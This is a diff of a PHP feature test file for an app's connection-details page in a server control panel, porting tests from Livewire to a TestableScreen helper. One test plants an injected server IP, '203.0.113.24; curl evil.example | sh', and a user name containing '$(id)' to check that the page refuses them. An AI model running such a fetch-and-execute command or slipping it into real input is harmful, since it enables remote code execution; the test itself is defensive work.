@@ -2,14 +2,14 @@
 
 namespace CipiGui\Tests\Feature;
 
-use CipiGui\Livewire\AppDetail;
-use CipiGui\Livewire\Concerns\InteractsWithCipiServer;
+use CipiGui\Screens\AppDetail;
+use CipiGui\Screens\Concerns\InteractsWithCipiServer;
 use CipiGui\Models\CipiServer;
 use CipiGui\Services\Access;
 use CipiGui\Tests\TestCase;
 use Illuminate\Http\Client\Request;
 use Illuminate\Support\Facades\Http;
-use Livewire\Livewire;
+use CipiGui\Screens\Testing\TestableScreen;
 use PHPUnit\Framework\Attributes\Test;
 
 /**
@@ -47,27 +47,27 @@ class AppConnectionDetailsTest extends TestCase
     #[Test]
     public function the_app_page_shows_its_user_the_ip_of_its_server_and_the_ssh_command(): void
     {
-        Livewire::test(AppDetail::class, ['name' => 'shop'])
+        TestableScreen::open(AppDetail::class, ['name' => 'shop'])
             ->assertSet('app.user', 'shop')
-            ->assertSeeHtml('<dt>User</dt>')
-            ->assertSeeHtml('data-app-user')
-            ->assertSeeHtml('<dt>Server IP</dt>')
-            ->assertSeeHtml('data-server-ip')
-            ->assertSeeHtml('<span class="copyable-text">203.0.113.24</span>')
-            ->assertSeeHtml('<dt>SSH</dt>')
-            ->assertSeeHtml('<span class="copyable-text">ssh shop@203.0.113.24</span>')
-            ->assertDontSeeHtml('data-server-ip-unknown');
+            ->assertSee('<dt>User</dt>')
+            ->assertSee('data-app-user')
+            ->assertSee('<dt>Server IP</dt>')
+            ->assertSee('data-server-ip')
+            ->assertSee('<span class="copyable-text">203.0.113.24</span>')
+            ->assertSee('<dt>SSH</dt>')
+            ->assertSee('<span class="copyable-text">ssh shop@203.0.113.24</span>')
+            ->assertDontSee('data-server-ip-unknown');
     }
 
     #[Test]
     public function the_ip_stays_in_the_header_on_every_tab(): void
     {
-        Livewire::test(AppDetail::class, ['name' => 'shop'])
+        TestableScreen::open(AppDetail::class, ['name' => 'shop'])
             ->call('setTab', 'artisan')
             ->assertSet('activeTab', 'artisan')
-            ->assertDontSeeHtml('<dt>Server IP</dt>')
-            ->assertSeeHtml('class="copyable font-mono text-xs text-soft"')
-            ->assertSeeHtml('<span class="copyable-text">203.0.113.24</span>');
+            ->assertDontSee('<dt>Server IP</dt>')
+            ->assertSee('class="copyable font-mono text-xs text-soft"')
+            ->assertSee('<span class="copyable-text">203.0.113.24</span>');
     }
 
     #[Test]
@@ -75,9 +75,9 @@ class AppConnectionDetailsTest extends TestCase
     {
         unset($this->shop['user']);
 
-        Livewire::test(AppDetail::class, ['name' => 'shop'])
+        TestableScreen::open(AppDetail::class, ['name' => 'shop'])
             ->assertSet('app.user', 'shop')
-            ->assertSeeHtml('<span class="copyable-text">ssh shop@203.0.113.24</span>');
+            ->assertSee('<span class="copyable-text">ssh shop@203.0.113.24</span>');
     }
 
     #[Test]
@@ -85,14 +85,14 @@ class AppConnectionDetailsTest extends TestCase
     {
         $this->server->forceFill(['ip' => null])->save();
 
-        Livewire::test(AppDetail::class, ['name' => 'shop'])
-            ->assertSeeHtml('data-app-user')
-            ->assertSeeHtml('data-server-ip-unknown')
+        TestableScreen::open(AppDetail::class, ['name' => 'shop'])
+            ->assertSee('data-app-user')
+            ->assertSee('data-server-ip-unknown')
             ->assertSee('Not known yet')
-            ->assertDontSeeHtml('data-ssh-command')
-            ->assertDontSeeHtml('<dt>SSH</dt>')
+            ->assertDontSee('data-ssh-command')
+            ->assertDontSee('<dt>SSH</dt>')
             // No request is made to learn it: the page shows what the panel keeps.
-            ->assertDontSeeHtml('copyable font-mono text-xs text-soft');
+            ->assertDontSee('copyable font-mono text-xs text-soft');
 
         Http::assertNotSent(fn (Request $r) => parse_url($r->url(), PHP_URL_PATH) === '/api/status');
     }
@@ -102,8 +102,8 @@ class AppConnectionDetailsTest extends TestCase
     {
         $this->server->forceFill(['ip' => '2001:db8::24'])->save();
 
-        Livewire::test(AppDetail::class, ['name' => 'shop'])
-            ->assertSeeHtml('<span class="copyable-text">ssh shop@2001:db8::24</span>');
+        TestableScreen::open(AppDetail::class, ['name' => 'shop'])
+            ->assertSee('<span class="copyable-text">ssh shop@2001:db8::24</span>');
     }
 
     #[Test]
@@ -113,10 +113,10 @@ class AppConnectionDetailsTest extends TestCase
         $this->server->forceFill(['ip' => '203.0.113.24; curl evil.example | sh'])->save();
         $this->shop['user'] = 'shop $(id)';
 
-        Livewire::test(AppDetail::class, ['name' => 'shop'])
+        TestableScreen::open(AppDetail::class, ['name' => 'shop'])
             ->assertSet('app.user', 'shop')
-            ->assertSeeHtml('data-server-ip-unknown')
-            ->assertDontSeeHtml('data-ssh-command')
+            ->assertSee('data-server-ip-unknown')
+            ->assertDontSee('data-ssh-command')
             ->assertDontSee('evil.example')
             ->assertDontSee('$(id)');
 
@@ -156,15 +156,15 @@ class AppConnectionDetailsTest extends TestCase
         Access::flush();
         $this->actingAs($member);
 
-        Livewire::test(AppDetail::class, ['name' => 'shop'])
-            ->assertSeeHtml('data-app-user')
-            ->assertSeeHtml('<span class="copyable-text">ssh shop@203.0.113.24</span>');
+        TestableScreen::open(AppDetail::class, ['name' => 'shop'])
+            ->assertSee('data-app-user')
+            ->assertSee('<span class="copyable-text">ssh shop@203.0.113.24</span>');
 
         // The hint of the unknown address names Connections without linking a page the member cannot open.
         $this->server->forceFill(['ip' => null])->save();
-        Livewire::test(AppDetail::class, ['name' => 'shop'])
-            ->assertSeeHtml('data-server-ip-unknown')
+        TestableScreen::open(AppDetail::class, ['name' => 'shop'])
+            ->assertSee('data-server-ip-unknown')
             ->assertSee('Connections by an admin')
-            ->assertDontSeeHtml('class="text-link">Connections</a>');
+            ->assertDontSee('class="text-link">Connections</a>');
     }
 }
